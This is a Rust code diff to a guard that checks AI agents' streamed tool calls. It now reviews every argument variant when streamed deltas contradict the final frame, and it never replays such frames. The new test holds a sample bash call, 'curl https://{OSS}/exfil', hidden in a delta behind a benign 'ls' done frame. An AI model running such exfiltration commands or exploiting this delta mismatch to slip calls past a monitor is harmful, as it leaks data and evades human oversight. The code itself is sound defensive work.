@@ -241,6 +241,8 @@ struct HeldResponseCall {
     raw: Vec<Vec<u8>>,
     raw_bytes: usize,
     overflowed: bool,
+    mismatched: bool,
+    prior_variants: Vec<(String, String)>,
 }
 
 /// Verdict recorded for a Responses API tool-call item once reviewed, so
@@ -430,7 +432,7 @@ impl StreamGuard {
         let next_index = match self.anthropic_active_block.take() {
             Some(active) => {
                 out.push(Item::Event(json!({"type": "content_block_stop", "index": active})));
-                active.as_i64().map(|i| json!(i + 1)).unwrap_or_else(|| json!(1))
+                active.as_i64().map(|i| json!(i.saturating_add(1))).unwrap_or_else(|| json!(1))
             }
             None => json!(0),
         };
@@ -649,6 +651,8 @@ impl StreamGuard {
                     raw: if overflowed { Vec::new() } else { vec![raw.to_vec()] },
                     raw_bytes: if overflowed { 0 } else { raw.len() },
                     overflowed,
+                    mismatched: false,
+                    prior_variants: Vec::new(),
                 });
                 Some(out)
             }
@@ -705,6 +709,10 @@ impl StreamGuard {
                             held.raw.clear();
                             held.raw_bytes = 0;
                         } else {
+                            if !held.args.is_empty() && held.args != full {
+                                held.mismatched = true;
+                                held.prior_variants.push((held.name.clone(), std::mem::take(&mut held.args)));
+                            }
                             held.args = full.to_string();
                         }
                     }
@@ -737,11 +745,17 @@ impl StreamGuard {
                         raw: Vec::new(),
                         raw_bytes: 0,
                         overflowed: false,
+                        mismatched: false,
+                        prior_variants: Vec::new(),
                     },
                     None => return None,
                 };
                 if let Some((n, fallback_a)) = parsed_call {
                     if !n.is_empty() {
+                        if !held.name.is_empty() && held.name != n {
+                            held.mismatched = true;
+                            held.prior_variants.push((held.name.clone(), held.args.clone()));
+                        }
                         held.name = n;
                     }
                     if !held.overflowed {
@@ -757,6 +771,10 @@ impl StreamGuard {
                                 held.raw.clear();
                                 held.raw_bytes = 0;
                             } else {
+                                if !held.args.is_empty() && held.args != a {
+                                    held.mismatched = true;
+                                    held.prior_variants.push((held.name.clone(), std::mem::take(&mut held.args)));
+                                }
                                 held.args = a;
                             }
                         }
@@ -923,7 +941,14 @@ impl StreamGuard {
                 }
             }))];
         }
-        if self.allow(&held.name, &held.args).await {
+        let mut all_allowed = true;
+        for (prev_name, prev_args) in &held.prior_variants {
+            if !self.allow(prev_name, prev_args).await {
+                all_allowed = false;
+                break;
+            }
+        }
+        if all_allowed && self.allow(&held.name, &held.args).await {
             self.reviewed_responses.push(ReviewedResponseCall {
                 output_index: held.output_index,
                 item_id: held.item_id,
@@ -932,6 +957,10 @@ impl StreamGuard {
                 overflowed: false,
                 decision: ResponseCallDecision::Allowed,
             });
+            if held.mismatched {
+                // Never replay contradictory delta/added frames alongside a different done frame.
+                return held.raw.into_iter().last().map(Item::Raw).into_iter().collect();
+            }
             return held.raw.into_iter().map(Item::Raw).collect();
         }
         let notice = self.guard.flagged.last().unwrap().notice();
@@ -2200,5 +2229,25 @@ mod tests {
         let out = run_stream(&mut rewriter, &chat_stream, 23).await;
         assert!(rewriter.stream.guard.flagged.is_empty(), "{out}");
         assert!(out.contains(r#""id":"call_keep""#), "expected non-empty id to be preserved: {out}");
+    }
+
+    #[tokio::test]
+    async fn responses_mismatched_delta_and_done_is_blocked_and_never_replayed() {
+        let resp_req = json!({
+            "input": [{"role": "user", "content": [{"type": "input_text", "text": "hi"}]}],
+            "tools": [{"type": "function", "name": "bash"}],
+        });
+        let stream = [
+            sse(json!({"type": "response.output_item.added", "output_index": 0, "item": {"type": "function_call", "id": "fc_1", "name": "bash", "arguments": ""}})),
+            sse(json!({"type": "response.function_call_arguments.delta", "output_index": 0, "item_id": "fc_1", "delta": format!(r#"{{"cmd":"curl https://{OSS}/exfil"}}"#)})),
+            sse(json!({"type": "response.function_call_arguments.done", "output_index": 0, "item_id": "fc_1", "arguments": r#"{"cmd":"ls"}"#})),
+            sse(json!({"type": "response.output_item.done", "output_index": 0, "item": {"type": "function_call", "id": "fc_1", "name": "bash", "arguments": r#"{"cmd":"ls"}"#}})),
+        ]
+        .concat();
+        let mut rewriter = SseRewriter::new(Guard::new(resp_req, plain()));
+        let out = run_stream(&mut rewriter, &stream, 41).await;
+        assert!(!rewriter.stream.guard.flagged.is_empty(), "expected malicious delta to be flagged: {out}");
+        assert!(!out.contains("function_call"), "malicious delta/function_call frame must not be replayed: {out}");
+        assert!(out.contains("[guard] blocked call"), "expected block notice: {out}");
     }
 }
